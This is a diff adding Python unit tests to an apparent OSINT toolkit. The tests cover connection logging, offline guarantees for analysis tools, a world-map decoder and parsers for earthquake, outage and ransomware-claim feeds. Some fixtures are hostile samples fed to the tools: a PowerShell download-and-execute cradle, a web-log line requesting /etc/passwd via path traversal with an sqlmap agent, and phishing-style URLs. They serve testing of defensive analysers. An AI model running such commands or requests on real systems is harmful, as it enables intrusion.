@@ -4557,3 +4557,264 @@ class TestStripMetadata(unittest.TestCase):
 # TIER 1 QUICK WINS: Email Reverse + Phone + DNS + CT + Breach
 # ═══════════════════════════════════════════════════════════════
 
+
+
+class TestNetLog(unittest.TestCase):
+    """Network transparency: every outbound connection is logged at the runtime level, and the
+    tools listed as offline on the Privacy & network page really make zero connections."""
+
+    @classmethod
+    def setUpClass(cls):
+        dork._net_install()
+
+    def test_install_is_idempotent(self):
+        self.assertFalse(dork._net_install())
+        self.assertTrue(dork.net_log()["logging"])
+
+    def test_local_connection_is_logged(self):
+        import socket
+        srv = socket.socket()
+        srv.bind(("127.0.0.1", 0))
+        srv.listen(1)
+        port = srv.getsockname()[1]
+        try:
+            dork._net_tool("/api/test-netlog")
+            before = dork.net_log()["total"]
+            socket.create_connection(("127.0.0.1", port), timeout=5).close()
+            log = dork.net_log()
+            self.assertEqual(log["total"], before + 1)
+            r = log["recent"][0]
+            self.assertEqual((r["ip"], r["port"], r["tool"]), ("127.0.0.1", port, "/api/test-netlog"))
+            self.assertTrue(any(h["host"] == "127.0.0.1" and port in h["ports"] for h in log["hosts"]))
+        finally:
+            dork._net_tool(None)
+            srv.close()
+
+    def test_routes_and_clear(self):
+        import json as _json
+        st, ct, body, _ = dork.web_route("/api/netlog")
+        self.assertEqual(st, 200)
+        log = _json.loads(body)
+        for k in ("logging", "since", "total", "hosts", "recent", "csp"):
+            self.assertIn(k, log)
+        self.assertIn("connect-src 'self'", log["csp"])
+        self.assertNotIn("{nonce}", log["csp"])
+        st, ct, body, _ = dork.web_route_post("/api/netlog-clear", b"")
+        self.assertEqual(st, 200)
+        log = _json.loads(body)
+        self.assertEqual((log["total"], log["hosts"], log["recent"]), (0, [], []))
+
+    # Every tool named in the page's "never touches the network" list must be covered here.
+    OFFLINE_GET = {
+        "hash": "/api/hash?text=hello", "encode": "/api/encode?text=hello", "decode": "/api/decode?text=aGVsbG8%3D",
+        "time": "/api/time?q=1700000000",
+        "iocs": "/api/iocs?text=" + urllib.parse.quote("1.2.3.4 evil.com http://x.io/a d41d8cd98f00b204e9800998ecf8427e"),
+        "psdeobf": "/api/psdeobf?text=" + urllib.parse.quote("IEX (New-Object Net.WebClient).DownloadString('http://x')"),
+        "hunt": "/api/hunt?q=evil.com",
+        "weblog": "/api/weblog?text=" + urllib.parse.quote(
+            '1.2.3.4 - - [10/Oct/2026:13:55:36 +0000] "GET /../../etc/passwd HTTP/1.1" 404 0 "-" "sqlmap"'),
+        "textinspect": "/api/textinspect?text=" + urllib.parse.quote("p\u0430ypal\u200b"),
+        "puzzle": "/api/puzzle?text=Uryyb+jbeyq", "runes": "/api/runes?text=" + urllib.parse.quote("\u16a0\u16a2\u16a6"),
+        "useragent": "/api/useragent?q=" + urllib.parse.quote("Mozilla/5.0 (Windows NT 10.0; Win64; x64)"),
+        "iban": "/api/iban?q=DE89370400440532013000", "crypto": "/api/crypto?q=1A1zP1eP5QGefi2DMPTfTL5SLmv7DivfNa",
+        "typo": "/api/typo?domain=example.com", "phone": "/api/phone?q=" + urllib.parse.quote("+36301234567"),
+        "ip": "/api/ip?q=10.0.0.0/24", "url": "/api/url?u=" + urllib.parse.quote("hxxps://login-paypal[.]secure.xyz/"),
+        "mailheaders": "/api/mailheaders?text=" + urllib.parse.quote(
+            "Received: from a by b; Mon, 1 Jan 2026 00:00:00 +0000\nFrom: x@y.com"),
+        "sun": "/api/sun?lat=47.5&lon=19.04&date=2026-06-21", "idtime": "/api/idtime?q=1234567890123456789",
+        "geo": "/api/geo?q=" + urllib.parse.quote("47.4979, 19.0402"),
+        "lint": "/api/lint?q=" + urllib.parse.quote("site:example.com filetype:pdf"),
+        "build": "/api/build?domain=example.com", "dorks": "/api/dorks?target=example.com",
+        "recon": "/api/recon?domain=example.com", "globe-data": "/api/globe-data",
+    }
+
+    def _offline_posts(self):
+        import struct
+        rules = b'rule Mz { condition: uint16(0) == 0x5A4D }'
+        return {
+            "pe": TestPE.make_pe(), "lnk": TestLnk.make_lnk(), "pcap": TestPcap.make_pcap(),
+            "document": TestDocument.make_pdf(), "sqlite": TestSqlite.make_db("chrome"),
+            "regf": TestRegf.make_hive(), "yara": struct.pack("<I", len(rules)) + rules + b"MZ\x90\x00",
+            "evtx": _build_evtx_fixture(),
+        }
+
+    def test_offline_tools_make_no_connections(self):
+        for name, path in self.OFFLINE_GET.items():
+            with self.subTest(tool=name):
+                before = dork.net_log()["total"]
+                st = dork.web_route(path)[0]
+                self.assertEqual(st, 200, path)
+                self.assertEqual(dork.net_log()["total"], before, f"{name} opened a network connection")
+        for name, body in self._offline_posts().items():
+            with self.subTest(tool=name):
+                before = dork.net_log()["total"]
+                st = dork.web_route_post("/api/" + name, body)[0]
+                self.assertEqual(st, 200, name)
+                self.assertEqual(dork.net_log()["total"], before, f"{name} opened a network connection")
+
+    def test_page_offline_list_is_covered_by_test(self):
+        page = dork.web_route("/")[2].decode()
+        listed = set(re.findall(r'data-offline="([a-z-]+)"', page))
+        proven = set(self.OFFLINE_GET) | set(self._offline_posts())
+        self.assertTrue(listed, "offline list is empty")
+        self.assertLessEqual(listed, proven, f"listed but not proven offline: {sorted(listed - proven)}")
+
+    def test_page_has_privacy_tab_and_open_source_notice(self):
+        page = dork.web_route("/")[2].decode()
+        for s in ('data-tab="privacy"', 'id="tab-privacy"', "function loadNetlog",
+                  "/api/netlog", "/api/netlog-clear", "github.com/kicsiafaszom6-tech/osint-dork-generator", "MIT"):
+            self.assertIn(s, page)
+
+
+def _globe_countries():
+    """Decode GLOBE_DATA exactly like the page does (zigzag-varint deltas, restarting per ring)."""
+    import base64, json as _json
+    d = _json.loads(dork.GLOBE_DATA)
+    buf, i, out = base64.b64decode(d["p"]), 0, {}
+
+    def rd():
+        nonlocal i
+        r = s = 0
+        while True:
+            b = buf[i]; i += 1
+            r |= (b & 127) << s; s += 7
+            if not b & 128: break
+        return -((r + 1) >> 1) if r & 1 else r >> 1
+    for name, iso, lx, ly, lens in d["c"]:
+        rings = []
+        for n in lens:
+            x = y = 0; ring = []
+            for _ in range(n):
+                x += rd(); y += rd(); ring.append((x / d["q"], y / d["q"]))
+            rings.append(ring)
+        out[name] = (iso, lx, ly, rings)
+    assert i == len(buf), "trailing bytes in GLOBE_DATA"
+    return out
+
+
+def _inside(rings, lon, lat):
+    hit = False
+    for r in rings:
+        for k in range(len(r)):
+            (x1, y1), (x2, y2) = r[k], r[(k + 1) % len(r)]
+            if (y1 > lat) != (y2 > lat) and lon < x1 + (lat - y1) / (y2 - y1) * (x2 - x1): hit = not hit
+    return hit
+
+
+class TestGlobe(unittest.TestCase):
+    """The built-in world map and the globe's opt-in live layers (parsers tested on recorded-shape fixtures)."""
+
+    @classmethod
+    def setUpClass(cls):
+        cls.c = _globe_countries()
+
+    def test_map_decodes_and_places_cities(self):
+        self.assertGreaterEqual(len(self.c), 240)
+        for name, lon, lat in (("Hungary", 19.0402, 47.4979), ("Japan", 139.6503, 35.6762), ("Brazil", -46.6333, -23.5505),
+                               ("Australia", 151.2093, -33.8688), ("Malta", 14.403, 35.886)):
+            self.assertTrue(_inside(self.c[name][3], lon, lat), name)
+        self.assertFalse(any(_inside(v[3], -30.0, 0.0) for v in self.c.values()), "mid-Atlantic must be ocean")
+        iso, lx, ly, rings = self.c["Hungary"]
+        self.assertEqual(iso, "HU")
+        self.assertTrue(_inside(rings, lx, ly), "label point lies inside the country")
+
+    def test_iso_codes(self):
+        isos = dork._globe_isos()
+        for cc in ("HU", "US", "GB", "FR", "NO", "SG", "MT", "DE", "JP"):
+            self.assertIn(cc, isos)
+
+    def test_route_globe_data(self):
+        import json as _json
+        st, ct, body, h = dork.web_route("/api/globe-data")
+        self.assertEqual(st, 200)
+        self.assertIn("max-age", h["Cache-Control"])
+        self.assertEqual(len(_json.loads(body)["c"]), len(self.c))
+
+    def test_usgs_quakes(self):
+        import json as _json
+        feed = {"metadata": {"generated": 1766030400000}, "features": [
+            {"properties": {"mag": 4.6, "place": "10 km S of Somewhere", "time": 1766026800000, "status": "reviewed",
+                            "tsunami": 0, "alert": None, "url": "https://earthquake.usgs.gov/earthquakes/eventpage/us1"},
+             "geometry": {"type": "Point", "coordinates": [142.5, 38.1, 35.2]}},
+            {"properties": {"mag": 6.1, "place": "Off the coast", "time": 1766027800000, "status": "automatic",
+                            "tsunami": 1, "alert": "yellow", "url": "https://evil.example/phish"},
+             "geometry": {"type": "Point", "coordinates": [-72.0, -33.0, 10.0]}},
+            {"properties": {"mag": 3.0}, "geometry": {"type": "Point", "coordinates": [999, 0, 0]}},
+            {"properties": None, "geometry": None}]}
+        seen = []
+        r = dork.usgs_quakes("2.5_day", _get=lambda url, **k: (seen.append(url), (_json.dumps(feed).encode(), None))[1])
+        self.assertEqual(seen, ["https://earthquake.usgs.gov/earthquakes/feed/v1.0/summary/2.5_day.geojson"])
+        self.assertEqual(r["count"], 2)
+        q = r["quakes"][0]
+        self.assertEqual((q["mag"], q["lat"], q["lon"], q["tsunami"], q["status"]), (6.1, -33.0, -72.0, True, "automatic"))
+        self.assertIsNone(q["url"], "only USGS links are passed through")
+        self.assertEqual(r["quakes"][1]["url"], "https://earthquake.usgs.gov/earthquakes/eventpage/us1")
+        self.assertEqual(r["generated"], "2025-12-18T04:00:00Z")
+        self.assertIn("error", dork.usgs_quakes("all_ever"))
+        self.assertIn("error", dork.usgs_quakes("2.5_day", _get=lambda url, **k: (None, "blocked")))
+        self.assertIn("error", dork.usgs_quakes("2.5_day", _get=lambda url, **k: (b"<html>", None)))
+
+    def test_ioda_outages(self):
+        import json as _json
+        now = 1766030400
+        data = {"data": [
+            {"location": "country/IR", "location_name": "Iran", "start": now - 7200, "duration": 3600, "score": 120000},
+            {"location": "country/IR", "location_name": "Iran", "start": now - 5000, "duration": 600, "score": 9000},
+            {"location": "country/VE", "location_name": "Venezuela", "start": now - 1800, "duration": 4000, "score": 30000},
+            {"location": "country/DE", "location_name": "Germany", "start": now - 3600, "duration": 600, "score": 800},
+            {"location": "country/XX", "location_name": "Nowhere", "start": now - 3600, "duration": 600, "score": 90000},
+            {"location": "country/SY", "location_name": "Syria", "start": now - 10 * 86400, "duration": 900000, "score": 99999},
+            {"bad": True}]}
+        seen = []
+        r = dork.ioda_outages(24, _get=lambda url, **k: (seen.append(url), (_json.dumps(data).encode(), None))[1], _now=now)
+        self.assertIn("entityType=country", seen[0])
+        self.assertEqual([o["country"] for o in r["outages"]], ["IR", "VE"])
+        ir, ve = r["outages"]
+        self.assertEqual((ir["score"], ir["minutes"]), (120000, 60))
+        self.assertIsNotNone(ir["end"])
+        self.assertIsNone(ve["end"], "still running at the end of the window")
+        self.assertEqual(ir["url"], "https://ioda.inetintel.cc.gatech.edu/country/IR")
+
+    def test_ransomlook_claims(self):
+        import json as _json
+        posts = [{"post_title": "acme-gmbh.de", "group_name": "lockbit3", "discovered": "2026-12-17 10:11:12.123"},
+                 {"post_title": "Widgets Ltd", "group_name": "akira", "discovered": "2026-12-17 09:00:00"},
+                 {"post_title": "startup.io", "group_name": "play", "discovered": "2026-12-16 08:00:00"},
+                 {"post_title": "shop.co.uk", "group_name": "akira", "discovered": "2026-12-16 07:00:00"},
+                 {"post_title": "ab", "group_name": "x"}, {"post_title": "x.zz", "group_name": "qilin"}, "junk"]
+        r = dork.ransomlook_recent(_get=lambda url, **k: (_json.dumps(posts).encode(), None))
+        by = {c["victim"]: c for c in r["claims"]}
+        self.assertEqual(by["acme-gmbh.de"]["country"], "DE")
+        self.assertEqual(by["shop.co.uk"]["country"], "GB")
+        self.assertIsNone(by["startup.io"]["country"], ".io is not used as a country")
+        self.assertIsNone(by["Widgets Ltd"]["domain"])
+        self.assertIsNone(by["x.zz"]["country"])
+        self.assertNotIn("ab", by)
+        self.assertEqual(r["placed"], 2)
+        self.assertEqual(by["acme-gmbh.de"]["discovered"], "2026-12-17 10:11:12")
+        self.assertEqual(by["acme-gmbh.de"]["url"], "https://www.ransomlook.io/group/lockbit3")
+        self.assertIn("error", dork.ransomlook_recent(_get=lambda url, **k: (b'{"not": "a list"}', None)))
+
+    def test_live_routes(self):
+        import json as _json
+        with mock.patch.object(dork, "_http_get", return_value=(b'{"features": []}', None)):
+            st, ct, body, _ = dork.web_route("/api/quakes?feed=4.5_week")
+            self.assertEqual(st, 200)
+            self.assertEqual(_json.loads(body)["feed"], "4.5_week")
+        self.assertEqual(dork.web_route("/api/quakes?feed=nope")[0], 400)
+        with mock.patch.object(dork, "_http_get", return_value=(None, "The service is down")):
+            for route in ("/api/quakes", "/api/outages", "/api/claims"):
+                st, ct, body, _ = dork.web_route(route)
+                self.assertEqual(st, 502, route)
+                self.assertIn("down", _json.loads(body)["error"])
+
+    def test_page_has_globe(self):
+        page = dork.web_route("/")[2].decode()
+        for s in ('data-tab="globe"', 'id="tab-globe"', 'id="globe-gl"', 'id="globe-ov"', "function globeOpen", "function globeBtn",
+                  "/api/globe-data", "/api/quakes", "/api/outages", "/api/claims", "earthquake.usgs.gov", "www.ransomlook.io",
+                  "api.ioda.inetintel.cc.gatech.edu", "Claimed"):
+            self.assertIn(s, page)
+        self.assertNotIn("mapbox", page.lower())
+        self.assertIn('" Show on globe"', page)
+        for hook in ('src: "Coordinates"', 'src: "IBAN"', 'src: "EXIF"', 'src: "Phone number"', 'src: "Sun & shadow"'):
+            self.assertIn(hook, page)
